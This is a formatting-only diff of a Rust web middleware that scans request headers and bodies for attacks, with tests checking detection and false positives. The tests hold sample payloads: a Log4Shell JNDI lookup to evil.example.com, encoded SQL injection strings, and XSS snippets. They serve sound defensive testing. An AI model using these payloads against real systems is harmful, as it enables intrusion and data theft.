@@ -30,7 +30,13 @@ use security_rust::{DetectionResult, RiskLevel, Scanner, Severity};
 const BODY_LIMIT: usize = 64 * 1024;
 
 /// 扫的请求头：Host 头与 Log4Shell 的载体、UA/Referer/Origin 是 XSS 与开放重定向的常客。
-const SCAN_HEADERS: [&str; 5] = ["host", "user-agent", "referer", "origin", "x-forwarded-host"];
+const SCAN_HEADERS: [&str; 5] = [
+    "host",
+    "user-agent",
+    "referer",
+    "origin",
+    "x-forwarded-host",
+];
 
 /// 一个扫描目标：串 + 它是不是「host 类」头（过滤规则见 [`is_self_address_noise`]）。
 struct Target {
@@ -40,7 +46,10 @@ struct Target {
 
 impl Target {
     fn url(text: impl Into<String>) -> Self {
-        Self { text: text.into(), host_like: false }
+        Self {
+            text: text.into(),
+            host_like: false,
+        }
     }
 
     /// 从头的名字与（已按 [`header_target`] 裁剪的）值建目标。
@@ -58,12 +67,18 @@ impl Target {
 /// Origin 的正常请求都 403 掉（本机测试与内网部署必中，整个后台都用不了）。
 /// 载荷（Log4Shell / XSS / 穿越）在路径与查询里，所以这两类头**只扫 authority 之后的部分**。
 fn header_target<'a>(name: &str, value: &'a str) -> &'a str {
-    if name == "referer" || name == "origin" { url_payload(value) } else { value }
+    if name == "referer" || name == "origin" {
+        url_payload(value)
+    } else {
+        value
+    }
 }
 
 /// 去掉 `scheme://authority`，留下路径与查询（没有 authority 就原样返回）。
 fn url_payload(value: &str) -> &str {
-    let Some(i) = value.find("://") else { return value };
+    let Some(i) = value.find("://") else {
+        return value;
+    };
     match value[i + 3..].find('/') {
         Some(j) => &value[i + 3 + j..],
         // 只有 authority（Origin 就是这种形态）：没有路径可扫
@@ -139,7 +154,10 @@ pub async fn scan_mw(State(state): State<AppState>, req: Request, next: Next) ->
         return next.run(req).await;
     };
 
-    let blocked = state.cfg.security_scan.is_some_and(|threshold| hit.level >= threshold);
+    let blocked = state
+        .cfg
+        .security_scan
+        .is_some_and(|threshold| hit.level >= threshold);
     let (method, path) = (req.method().clone(), req.uri().path().to_string());
     tracing::warn!(
         "安全扫描命中 等级 {} 检测器 {} {} {}",
@@ -214,7 +232,10 @@ fn scan_targets(scanner: &Scanner, targets: &[Target]) -> Option<Hit> {
             continue;
         }
         let level = security_rust::assess(&results).level;
-        let hit = hit.get_or_insert(Hit { level, detectors: Vec::new() });
+        let hit = hit.get_or_insert(Hit {
+            level,
+            detectors: Vec::new(),
+        });
         hit.level = hit.level.max(level);
         for r in results {
             if !hit.detectors.contains(&r.attack_type) {
@@ -241,7 +262,11 @@ fn is_scannable(headers: &HeaderMap) -> bool {
         .get(header::CONTENT_TYPE)
         .and_then(|v| v.to_str().ok())
         .is_some_and(|v| {
-            v.split(';').next().unwrap_or("").trim().eq_ignore_ascii_case("application/json")
+            v.split(';')
+                .next()
+                .unwrap_or("")
+                .trim()
+                .eq_ignore_ascii_case("application/json")
         });
     is_json
         && headers
@@ -274,10 +299,13 @@ mod tests {
             ("content-type", "application/json"),
             ("content-length", "123"),
         ])));
-        assert!(is_scannable(&headers(&[
-            ("content-type", "application/json; charset=utf-8"),
-            ("content-length", "65536"),
-        ])), "上限本身要认");
+        assert!(
+            is_scannable(&headers(&[
+                ("content-type", "application/json; charset=utf-8"),
+                ("content-length", "65536"),
+            ])),
+            "上限本身要认"
+        );
         assert!(
             !is_scannable(&headers(&[
                 ("content-type", "application/json"),
@@ -336,7 +364,10 @@ mod tests {
         for (name, value) in [
             ("host", "127.0.0.1:8080"),
             ("x-forwarded-host", "admin.internal.example.com"),
-            ("user-agent", "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/120.0.0.0 Safari/537.36"),
+            (
+                "user-agent",
+                "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/120.0.0.0 Safari/537.36",
+            ),
             ("user-agent", "reqwest/0.12.5"),
             // 本机 / 内网 / 域名三种正常 Referer（浏览器自动填的就是本系统自己）
             ("referer", "http://127.0.0.1:8080/system/admin"),
@@ -357,9 +388,20 @@ mod tests {
     /// 拦截模式下每个正常请求都 403（插件实测行为，别改回去）。
     #[test]
     fn url_headers_drop_the_authority_but_keep_the_payload() {
-        assert_eq!(url_payload("http://127.0.0.1:8080/system/admin"), "/system/admin");
-        assert_eq!(url_payload("https://admin.example.com"), "/", "Origin 只有 authority");
-        assert_eq!(url_payload("host:port"), "host:port", "不是完整 URL：原样扫");
+        assert_eq!(
+            url_payload("http://127.0.0.1:8080/system/admin"),
+            "/system/admin"
+        );
+        assert_eq!(
+            url_payload("https://admin.example.com"),
+            "/",
+            "Origin 只有 authority"
+        );
+        assert_eq!(
+            url_payload("host:port"),
+            "host:port",
+            "不是完整 URL：原样扫"
+        );
 
         let scanner = Scanner::default();
         let hit = scan_targets(
@@ -379,22 +421,34 @@ mod tests {
     #[test]
     fn host_self_address_is_not_a_hit() {
         let scanner = Scanner::default();
-        for host in ["127.0.0.1:8080", "192.168.1.10:8080", "10.244.1.5", "admin.internal:8080"] {
+        for host in [
+            "127.0.0.1:8080",
+            "192.168.1.10:8080",
+            "10.244.1.5",
+            "admin.internal:8080",
+        ] {
             assert!(
                 scan_targets(&scanner, &[Target::header("host", host)]).is_none(),
                 "本部署自己的地址不该算命中: {host}"
             );
         }
         assert!(
-            scan_targets(&scanner, &[Target::header("x-forwarded-host", "10.244.1.5")]).is_none(),
+            scan_targets(
+                &scanner,
+                &[Target::header("x-forwarded-host", "10.244.1.5")]
+            )
+            .is_none(),
             "X-Forwarded-Host 同理（k8s 按 Pod IP 互调是日常）"
         );
         // 同一个字面量出现在**内容**里（查询串 / 体）照旧留痕：弱档也是信号
         assert!(scan_targets(&scanner, &[Target::url("10.0.0.1")]).is_some());
         // Host 里的强档载荷（Log4Shell / 头注入）不能被这条过滤带走
         assert!(
-            scan_targets(&scanner, &[Target::header("host", "${jndi:ldap://evil.example.com/a}")])
-                .is_some(),
+            scan_targets(
+                &scanner,
+                &[Target::header("host", "${jndi:ldap://evil.example.com/a}")]
+            )
+            .is_some(),
             "Host 头是 Log4Shell 的载体，必须仍然命中"
         );
     }
@@ -407,7 +461,9 @@ mod tests {
         // 引号被编码掉的形态由 [`percent_encoded_payloads_are_decoded_and_hit`] 覆盖
         let hit = scan_targets(
             &scanner,
-            &[Target::url("/api/v1/health?q=1%20UNION%20SELECT%20password%20FROM%20admin")],
+            &[Target::url(
+                "/api/v1/health?q=1%20UNION%20SELECT%20password%20FROM%20admin",
+            )],
         )
         .expect("编码后的查询串 SQLi 必须命中");
         assert!(hit.level >= RiskLevel::High, "等级 {} 拦不住", hit.level);
@@ -418,8 +474,11 @@ mod tests {
         );
         assert!(hit.detail().contains("sql_injection"));
 
-        let hit = scan_targets(&scanner, &[Target::url(r#"{"name":"<img src=x onerror=alert(1)>"}"#)])
-            .expect("JSON 体里的 XSS 必须命中");
+        let hit = scan_targets(
+            &scanner,
+            &[Target::url(r#"{"name":"<img src=x onerror=alert(1)>"}"#)],
+        )
+        .expect("JSON 体里的 XSS 必须命中");
         assert!(hit.level >= RiskLevel::High);
     }
 
@@ -441,14 +500,20 @@ mod tests {
         // 编码后的 `1' OR '1'='1-- `：解码态要到 High 档（high 阈值下拦得住）
         let raw = "/api/v1/health?q=1%27%20OR%20%271%27%3D%271--%20";
         let decoded = decode_url(raw).expect("含 % 应解码");
-        let hit = scan_targets(&scanner, &[Target::url(raw.to_string()), Target::url(decoded)])
-            .expect("解码后必须命中");
+        let hit = scan_targets(
+            &scanner,
+            &[Target::url(raw.to_string()), Target::url(decoded)],
+        )
+        .expect("解码后必须命中");
         assert!(hit.level >= RiskLevel::High, "等级 {} 拦不住", hit.level);
 
         // 编码的 XSS：解码后要有命中（等级是 Low —— 插件的评分，high 档拦不住，见发版说明）
         let xss = decode_url("/api/v1/health?q=%3Cscript%3Ealert(1)%3C%2Fscript%3E").unwrap();
         assert_eq!(xss, "/api/v1/health?q=<script>alert(1)</script>");
-        assert!(scan_targets(&scanner, &[Target::url(xss)]).is_some(), "解码后的 XSS 要有命中");
+        assert!(
+            scan_targets(&scanner, &[Target::url(xss)]).is_some(),
+            "解码后的 XSS 要有命中"
+        );
 
         // 误报护栏：正常的中文百分号编码查询串，解码前后都不能过线
         let raw = "/api/v1/admins?name=%E5%BC%A0%E4%B8%89&page=1&size=10";
@@ -456,7 +521,11 @@ mod tests {
         assert_eq!(decoded, "/api/v1/admins?name=张三&page=1&size=10");
         for target in [raw, decoded.as_str()] {
             if let Some(hit) = scan_targets(&scanner, &[Target::url(target)]) {
-                assert!(hit.level < RiskLevel::High, "正常中文查询串被判 {}: {target}", hit.level);
+                assert!(
+                    hit.level < RiskLevel::High,
+                    "正常中文查询串被判 {}: {target}",
+                    hit.level
+                );
             }
         }
     }
@@ -482,7 +551,12 @@ mod tests {
         let mut deduped = hit.detectors.clone();
         deduped.sort_unstable();
         deduped.dedup();
-        assert_eq!(deduped.len(), hit.detectors.len(), "检测器名要去重: {:?}", hit.detectors);
+        assert_eq!(
+            deduped.len(),
+            hit.detectors.len(),
+            "检测器名要去重: {:?}",
+            hit.detectors
+        );
         assert!(hit.level >= RiskLevel::High);
         assert!(scan_targets(&scanner, &[Target::url("/api/v1/health")]).is_none());
     }
